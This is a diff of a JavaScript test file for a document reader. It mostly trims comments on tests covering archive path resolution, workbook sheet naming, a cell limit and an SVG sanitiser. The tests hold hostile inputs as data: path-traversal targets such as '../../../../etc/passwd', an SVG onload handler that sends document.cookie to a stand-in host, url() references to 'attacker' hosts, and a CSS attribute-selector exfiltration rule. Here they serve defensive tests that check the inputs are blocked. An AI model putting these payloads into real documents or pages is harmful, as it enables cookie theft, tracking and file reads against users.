@@ -1,17 +1,6 @@
-// The document reader's four decisions (ui/documents.ts).
-//
-// Most of that module walks a parsed XML tree and needs a DOM to test. These
-// four don't - they're where the module decides rather than copies, and two
-// are the difference between a reader and a way out of the archive.
-//
-// resolveFrom() matters most: a relationship target is resolved then looked
-// up in the archive's own key set, never opened as a path. These tests hold
-// it to producing a key - a target climbing out of the package produces a
-// key absent from the archive, not a path on disk.
-//
-// It and slideNo() live in import/ooxml.ts, not the reader, since
-// import/slide.ts walks the same containers and the importer may not reach
-// into ui/.
+// The parts of the document reader that need no DOM (ui/documents.ts, and
+// import/ooxml.ts). resolveFrom() matters most: it must yield an archive key,
+// never a path out of the package.
 
 import { test } from 'node:test';
 import assert from 'node:assert/strict';
@@ -45,10 +34,7 @@ test('a relationship target resolves against the part that named it', () => {
 });
 
 test('a target that climbs out of the package cannot name anything outside it', () => {
-  // It resolves to some key, and the safety is that it's then looked up, not
-  // opened - no archive has an entry called this. A leading slash or a
-  // surviving `..` would be a path, not a key, if it ever reached something
-  // that opens paths.
+  // A leading slash or surviving `..` would be a path, not a key.
   for (const evil of ['../../../../etc/passwd', '/etc/passwd', '..\\..\\windows\\win.ini']) {
     const out = resolveFrom('word/', evil);
     assert.doesNotMatch(out, /(^|\/)\.\.(\/|$)/, out);
@@ -62,7 +48,6 @@ test('single dots and empty segments are dropped', () => {
 });
 
 test('a target that starts with a slash names a part from the package root', () => {
-  // It used to get the base in front: word/word/media/image1.png, no such entry.
   assert.equal(resolveFrom('word/', '/word/media/image1.png'), 'word/media/image1.png');
   assert.equal(resolveFrom('ppt/slides/', '/ppt/media/image2.png'), 'ppt/media/image2.png');
 });
@@ -144,8 +129,7 @@ test('an empty file has no rows', () => {
 });
 
 test('a workbook sheet is named by the tab that points at it, in tab order', () => {
-  // The third sheet's tab moved to the front: its part is still sheet3.xml,
-  // and pairing names with parts by position put "Summary" over sheet1.
+  // The third sheet's tab moved to the front; its part is still sheet3.xml.
   const parts = ['xl/worksheets/sheet1.xml', 'xl/worksheets/sheet2.xml', 'xl/worksheets/sheet3.xml'];
   const rels = new Map([
     ['rId1', 'worksheets/sheet1.xml'], ['rId2', 'worksheets/sheet2.xml'],
@@ -164,8 +148,7 @@ test('a workbook sheet is named by the tab that points at it, in tab order', () 
 });
 
 test('the cell ceiling is for the whole document, not each table in it', () => {
-  // A workbook of a thousand sheets drew a thousand times MAX_CELLS. A stand-in
-  // document is enough: tableOf() only makes elements and appends them.
+  // A stand-in document is enough: tableOf() only makes and appends elements.
   let made = 0;
   const saved = globalThis.document;
   globalThis.document = {
@@ -188,14 +171,9 @@ test('the cell ceiling is for the whole document, not each table in it', () => {
 // ---------------------------------------------------------------------------
 // scrub() - the SVG allow-list
 //
-// The app's single exception to "nothing that reads a foreign document may
-// touch innerHTML": an SVG is parsed detached, walked, and what survives is
-// imported. tests/csp.test.js asserts the second lock; this is the first,
-// previously untested in either direction.
-//
-// A fake element rather than a DOM, as tests/markdown.test.js and
-// tests/drawer.test.js do. Records only what scrub() touches: local name,
-// attribute map, children, text.
+// The one exception to "no innerHTML for foreign documents": an SVG is parsed
+// detached and walked (tests/csp.test.js holds the second lock). A fake element
+// records only what scrub() touches.
 // ---------------------------------------------------------------------------
 
 class El {
@@ -234,8 +212,7 @@ class El {
 }
 
 test('the root element is scrubbed, not only its children', () => {
-  // `<svg onload="...">` survived because the walk iterated node.children
-  // without checking the node it was handed.
+  // The walk must check the node it is handed, not only its children.
   const root = new El('svg', {
     xmlns: 'http://www.w3.org/2000/svg',
     onload: "fetch('//x/' + document.cookie)",
@@ -262,16 +239,12 @@ test('an event handler is dropped wherever it is', () => {
 });
 
 test('a style attribute is a reference to somewhere else', () => {
-  // The filter had no case for `style`, so
-  // style="fill:url(//attacker/track.svg#a)" reached the page and fired.
   const root = new El('svg', {}, [new El('rect', { style: 'fill:url(//attacker/track.svg#a)' })]);
   scrub(root);
   assert.equal(root.children[0].has('style'), false);
 });
 
 test('a presentation attribute may point only inside the drawing', () => {
-  // Only `style` was checked, so fill="url(//x)" and its siblings kept the
-  // request; the deploy's CSP was the one thing left in the way.
   const away = ['url(//x/a.svg#p)', 'URL( "https://x/a#p" )', "url('//x')", 'u\\72l(//x)'];
   const root = new El('svg', {}, [
     ...away.map(v => new El('rect', { fill: v, filter: v, mask: v, 'clip-path': v, 'marker-end': v })),
@@ -286,8 +259,7 @@ test('a presentation attribute may point only inside the drawing', () => {
 });
 
 test('a style element is emptied, because its CSS is not scoped to the drawing', () => {
-  // An inline <style> in an SVG subtree is a document stylesheet - nothing
-  // filtered text content, so an opened drawing could restyle the whole app.
+  // A <style> inside an SVG is a document stylesheet: it could restyle the app.
   const style = new El('style', {});
   style.text = '*{display:none} input[value^="a"]{background:url(//x/a)}';
   const root = new El('svg', {}, [style]);
@@ -297,8 +269,7 @@ test('a style element is emptied, because its CSS is not scoped to the drawing',
 });
 
 test('an xlink href is caught under any prefix the file chose', () => {
-  // A prefix is the author's to choose: binding the same namespace as `xl:`
-  // used to keep the attribute.
+  // The namespace prefix is the file author's to choose.
   const root = new El('svg', {}, [
     new El('use', { 'xlink:href': 'https://attacker/x.svg#a' }),
     new El('use', { 'xl:href': 'https://attacker/x.svg#a' }),
